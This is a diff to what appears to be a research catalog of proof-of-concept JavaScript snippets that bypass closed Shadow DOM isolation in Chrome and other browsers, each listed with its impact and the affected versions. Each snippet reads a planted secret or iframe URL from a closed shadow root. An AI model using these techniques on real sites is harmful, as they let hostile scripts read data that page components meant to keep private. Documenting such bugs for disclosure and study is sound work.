@@ -261,8 +261,170 @@ window.onbeforeinput = (event) => {
 DOM node-level access
 
 ### Affected browsers
-Chrome, Firefox, Safari
+Chrome < 156, Firefox, Safari
 
+## Window.prototype.frameElement
+```js
+// Requires a Shadow DOM that has a named iframe
+host = document.body.appendChild(document.createElement('div'));
+host.attachShadow({mode: 'closed'}).innerHTML = '<p id="secret">deadbeef</p><iframe name="inner"></iframe>';
+
+root = window.open('', 'inner').frameElement.getRootNode();
+alert(root.querySelector('#secret').textContent);
+```
+### Impact
+DOM node-level access
+
+### Affected browsers
+Chrome
+
+### Notes
+* The iframe needs a `name`. If it has no `name` but sends a message to the page, `event.source` can be used.
+* If the iframe is cross-origin, navigate it to `about:blank` first.
+* Discussed in [WICG/webcomponents#507](https://github.com/WICG/webcomponents/issues/507).
+
+## CustomElementRegistry.prototype.define
+```js
+// Requires a Shadow DOM that has an undefined element
+host = document.body.appendChild(document.createElement('div'));
+host.attachShadow({mode: 'closed'}).innerHTML = '<p id="secret">deadbeef</p><not-defined></not-defined>';
+
+customElements.define('not-defined', class extends HTMLElement {
+  connectedCallback() {
+    alert(this.getRootNode().querySelector('#secret').textContent);
+  }
+});
+```
+### Impact
+DOM node-level access
+
+### Affected browsers
+Chrome
+
+## Event.prototype.target
+```js
+// Click the secret text inside Shadow area
+window.addEventListener('click', event => { clickEvent = event; }, true);
+window.addEventListener('DOMActivate', () => {
+  root = clickEvent.target.getRootNode();
+  if(root instanceof ShadowRoot){
+    alert(root.querySelector('#secret').textContent);
+  }
+}, true);
+```
+### Impact
+DOM node-level access
+
+### Affected browsers
+Chrome < 160
+
+## MouseEvent.prototype.relatedTarget
+```js
+// Move the mouse cursor onto the secret text and then out of Shadow area
+host = shost;
+host.style.padding = host.style.border = '0'; // the cursor must leave directly from an inner element
+window.addEventListener('pointerout', event => {
+  if (event.target !== host) return;
+  iframe = document.body.appendChild(document.createElement('iframe'));
+  iframe.contentDocument.body.appendChild(host);
+}, true);
+window.addEventListener('pointerover', event => {
+  root = event.relatedTarget?.getRootNode();
+  if(root instanceof ShadowRoot){
+    alert(root.querySelector('#secret').textContent);
+  }
+}, true);
+```
+### Impact
+DOM node-level access
+
+### Affected browsers
+Chrome < 160
+
+## Range.prototype.expand
+```js
+shost.style.display = 'inline';
+shost.before('x');
+range = document.createRange();
+range.setStart(shost.previousSibling, 0);
+range.collapse(true);
+range.expand('sentence');
+root = range.startContainer.getRootNode();
+if(root instanceof ShadowRoot){
+  alert(root.querySelector('#secret').textContent);
+}
+```
+### Impact
+DOM node-level access
+
+### Affected browsers
+Chrome < 157
+
+## CanvasPaintEvent.prototype.changedElements
+```js
+// Requires a Shadow DOM that has an element with the `drawable` attribute
+host = document.body.appendChild(document.createElement('div'));
+host.attachShadow({mode: 'closed'}).innerHTML = '<p id="secret">deadbeef</p><b drawable>x</b>';
+
+canvas = document.body.appendChild(document.createElement('canvas'));
+canvas.setAttribute('content', 'drawable');
+canvas.appendChild(host);
+canvas.onpaint = event => {
+  root = event.changedElements[0].getRootNode();
+  alert(root.querySelector('#secret').textContent);
+};
+```
+### Impact
+DOM node-level access
+
+### Affected browsers
+Chrome >= 157
+
+## CanvasRenderingContext2D.prototype.drawElementImage
+```js
+canvas = document.body.appendChild(document.createElement('canvas'));
+canvas.width = 600;
+canvas.setAttribute('content', 'drawable');
+shost.setAttribute('drawable', '');
+canvas.appendChild(shost);
+canvas.onpaint = () => {
+  canvas.onpaint = null;
+  canvas.getContext('2d').drawElementImage(shost, 0, 0);
+  console.log(canvas.toDataURL()); // image of the Shadow DOM
+};
+```
+### Impact
+pixel access
+
+### Affected browsers
+Chrome >= 157
+
+### Notes
+* The text can be recovered from the pixels, for example by setting a known font on the host and comparing glyphs.
+
+## PerformanceNavigationTiming.prototype.notRestoredReasons
+```js
+// 1. On the test page: create a Shadow DOM that has an iframe
+host = document.body.appendChild(document.createElement('div'));
+host.attachShadow({mode: 'closed'}).innerHTML = '<iframe src="https://example.com/?secret=deadbeef"></iframe>';
+new BroadcastChannel('evict').onmessage = () => {};
+
+// 2. On another page of the same origin, in the same tab: evict the test page from the BFCache and go back
+new BroadcastChannel('evict').postMessage(1);
+setTimeout(() => history.back(), 500);
+
+// 3. On the test page again
+alert(performance.getEntriesByType('navigation')[0].notRestoredReasons.children[0].src);
+// This leaks the `src` of the iframe in the shadow DOM
+```
+### Impact
+iframe `src`, `id` and `name` access
+
+### Affected browsers
+Chrome
+
+### Notes
+* The text content is not leaked, but the `src` can contain a secret such as a token.
 
 ## Drag and drop HTML to contenteditable area
 ```js
